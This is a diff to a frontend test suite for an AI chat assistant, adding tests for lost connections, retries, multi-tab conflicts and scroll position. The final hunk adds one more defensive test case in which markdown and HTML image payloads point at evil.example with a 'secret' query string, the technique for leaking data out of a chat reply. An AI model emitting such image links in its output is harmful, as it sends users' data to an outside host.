@@ -42,7 +42,7 @@ function aStream() {
   };
 }
 
-type Asked = { method: string; path: string; body: { replyId: string; text: string; where: unknown } };
+type Asked = { method: string; path: string; body: { replyId: string; text: string; where: unknown }; signal: AbortSignal | null | undefined };
 let asked: Asked[];
 let answers: (request: Asked) => Response | Promise<Response>;
 
@@ -52,7 +52,7 @@ beforeEach(() => {
   asked = [];
   answers = () => json(nothingYet);
   vi.stubGlobal('fetch', async (path: string, init: RequestInit = {}) => {
-    const request = { method: init.method ?? 'GET', path, body: init.body ? (JSON.parse(init.body as string) as Asked['body']) : (null as never) };
+    const request = { method: init.method ?? 'GET', path, body: init.body ? (JSON.parse(init.body as string) as Asked['body']) : (null as never), signal: init.signal };
     asked.push(request);
     return answers(request);
   });
@@ -196,6 +196,82 @@ describe('Assistant', () => {
       expect(sent().map((request) => request.body.replyId)).toEqual(Array(2).fill(sent()[0]!.body.replyId));
     });
 
+    it('a message that never got there is still there once the connection is back', async () => {
+      answers = ({ method }) => {
+        if (method === 'POST') throw new TypeError('Failed to fetch');
+        return json(holding(reply({ asked: 'From before' })));
+      };
+      const user = openTheChat();
+      await log().findByText('From before');
+      await user.type(box(), 'And this week?{Enter}');
+      await log().findByText(/Your message was not sent/);
+
+      act(() => stand({ found: true }));
+      act(() => stand({ found: false }));
+
+      await vi.waitFor(() => expect(asked.filter((request) => request.method === 'GET')).toHaveLength(2));
+      expect(await log().findByRole('button', { name: 'Try again' })).toBeVisible();
+      expect(log().getByText('And this week?')).toBeVisible();
+    });
+
+    it('a message being sent as the connection goes is not lost either', async () => {
+      answers = ({ method, signal }) =>
+        method === 'POST' ? new Promise<Response>((_, refuse) => signal!.addEventListener('abort', () => refuse(signal!.reason as Error))) : json(nothingYet);
+      const user = openTheChat();
+      await screen.findByText(/What can I do for you/);
+      await user.type(box(), 'And this week?{Enter}');
+
+      act(() => stand({ found: true }));
+
+      expect(await log().findByText(/Your message was not sent/)).toBeVisible();
+      expect(log().getByText('And this week?')).toBeVisible();
+    });
+
+    it('one sent again while another tab’s is being answered goes back in the box', async () => {
+      let there = false;
+      answers = ({ method, path }) => {
+        if (path.endsWith('/stream')) return aStream().response;
+        if (method !== 'POST') return json(there ? holding(reply({ asked: 'From the other tab', status: 'running', settledAt: null })) : nothingYet);
+        if (!there) throw new TypeError('Failed to fetch');
+        return json({ error: 'another reply is being written', busy: true }, 409);
+      };
+      const user = openTheChat();
+      await screen.findByText(/What can I do for you/);
+      await user.type(box(), 'And this week?{Enter}');
+      await log().findByText(/Your message was not sent/);
+
+      there = true;
+      await user.click(log().getByRole('button', { name: 'Try again' }));
+
+      expect(await screen.findByText(/Your message is still in the box/)).toBeVisible();
+      expect(box()).toHaveValue('And this week?');
+    });
+
+    it('one this version does not know the reason of still reads, with the rest of the conversation', async () => {
+      answers = () => json(holding(reply({ asked: 'First' }), reply({ id: 'r2', position: 2, status: 'failed', reason: 'made-up-later' as never })));
+      openTheChat();
+
+      expect(await log().findByText('First')).toBeVisible();
+      expect(log().getByText(/Something went wrong in Cockpit/)).toBeVisible();
+    });
+
+    it('an answer whose connection broke is shown as it was saved, also where another tab has asked since', async () => {
+      const mine = reply({ status: 'running', settledAt: null });
+      const next = reply({ id: 'r2', position: 2, asked: 'From the other tab', status: 'running', settledAt: null });
+      let reads = 0;
+      answers = ({ path }) => {
+        if (path.endsWith('/r1/stream')) return json({}, 404);
+        if (path.endsWith('/r2/stream')) return aStream().response;
+        return json((reads += 1) === 1 ? holding(mine) : holding(reply({ parts: says('Two Items.') }), next));
+      };
+      openTheChat();
+
+      expect(await log().findByText('Two Items.')).toBeVisible();
+      expect(log().getByText('From the other tab')).toBeVisible();
+      expect(asked.some((request) => request.path.endsWith('/r2/stream'))).toBe(true);
+      expect(log().queryByText(/connection was lost/)).toBeNull();
+    });
+
     it('offline it says it needs a connection, keeps what you typed and sends nothing', async () => {
       const user = openTheChat();
       await screen.findByText(/What can I do for you/);
@@ -220,6 +296,46 @@ describe('Assistant', () => {
       expect(log().queryByText('Two Items.')).toBeNull();
       expect(log().getByText(/What can I do for you/)).toBeVisible();
       expect(asked.at(-1)).toMatchObject({ method: 'DELETE', path: '/v1/assistant/conversation?conversation=r1' });
+    });
+
+    it('and shows the one another tab began since, saying so, where it was that one that is kept', async () => {
+      let deleted = false;
+      answers = ({ method }) => {
+        if (method === 'DELETE') {
+          deleted = true;
+          return json({ result: 'nothing' });
+        }
+        return json(deleted ? holding(reply({ id: 'r9', asked: 'From the other tab' })) : holding(reply({ parts: says('Two Items.') })));
+      };
+      const user = openTheChat();
+      await log().findByText('Two Items.');
+
+      await user.click(screen.getByRole('button', { name: 'New conversation' }));
+
+      expect(await screen.findByText(/begun in another tab/)).toBeVisible();
+      expect(log().getByText('From the other tab')).toBeVisible();
+      await user.click(screen.getByRole('button', { name: 'New conversation' }));
+      expect(asked.filter((request) => request.method === 'DELETE').at(-1)!.path).toContain('conversation=r9');
+    });
+
+    it('a second time before the first is done, and sends no message typed in between', async () => {
+      let done = () => {};
+      answers = ({ method }) =>
+        method === 'DELETE' ? new Promise<Response>((resolve) => (done = () => resolve(json({ result: 'deleted' })))) : json(holding(reply({ parts: says('Two Items.') })));
+      const user = openTheChat();
+      await log().findByText('Two Items.');
+      await user.click(screen.getByRole('button', { name: 'New conversation' }));
+      const first = done;
+      await user.type(box(), 'Never mind{Enter}');
+
+      await user.click(screen.getByRole('button', { name: 'New conversation' }));
+      await act(async () => {
+        first();
+        done();
+      });
+
+      expect(log().queryByText('Never mind')).toBeNull();
+      expect(sent()).toHaveLength(0);
     });
 
     it('and brings it back, saying so, where it could not be deleted', async () => {
@@ -249,6 +365,33 @@ describe('Assistant', () => {
       const inOrder = [...screen.getByRole('log').querySelectorAll('p')].map((line) => line.textContent);
       expect(inOrder).toEqual(['First', 'Second', 'Third', 'Claude remembers from here', 'Fourth']);
     });
+
+    it('keeps what you are reading where it is, also while words arrive below', async () => {
+      const stream = aStream();
+      let bring = () => {};
+      answers = ({ path }) => {
+        if (path.endsWith('/stream')) return stream.response;
+        if (path.endsWith('?before=2')) return new Promise<Response>((resolve) => (bring = () => resolve(json(holding(reply({ asked: 'First' }))))));
+        return json({ ...holding(reply({ id: 'r2', position: 2, asked: 'Second', status: 'running', settledAt: null })), earlier: true });
+      };
+      openTheChat();
+      await log().findByText('Second');
+      const area = screen.getByRole('log');
+      let height = 1_000;
+      Object.defineProperty(area, 'scrollHeight', { get: () => height });
+      await stream.sends({ type: 'words', part: 'w1', text: 'Two ' });
+      area.scrollTop = 0;
+      area.dispatchEvent(new Event('scroll'));
+
+      height = 1_020;
+      await stream.sends({ type: 'words', part: 'w1', text: 'Items.' });
+      expect(area.scrollTop).toBe(0);
+      height = 1_520;
+      await act(async () => bring());
+
+      await log().findByText('First');
+      expect(area.scrollTop).toBe(500);
+    });
   });
 
   describe('Claude’s words cannot load anything from outside', () => {
@@ -262,6 +405,7 @@ describe('Assistant', () => {
     it.each([
       { situation: 'a picture', text: 'See ![a cat](https://evil.example/?q=secret)' },
       { situation: 'a picture by reference', text: 'See ![a cat][1]\n\n[1]: https://evil.example/?q=secret' },
+      { situation: 'a picture by reference inside a quote', text: '> See ![a cat][1]\n>\n> [1]: https://evil.example/?q=secret' },
       { situation: 'a picture inside a link', text: '[![a cat](https://evil.example/?q=secret)](https://elsewhere.example)' },
       { situation: 'a picture written as HTML', text: 'See <img src="https://evil.example/?q=secret">' },
     ])('$situation is its address and loads nothing', async ({ text }) => {
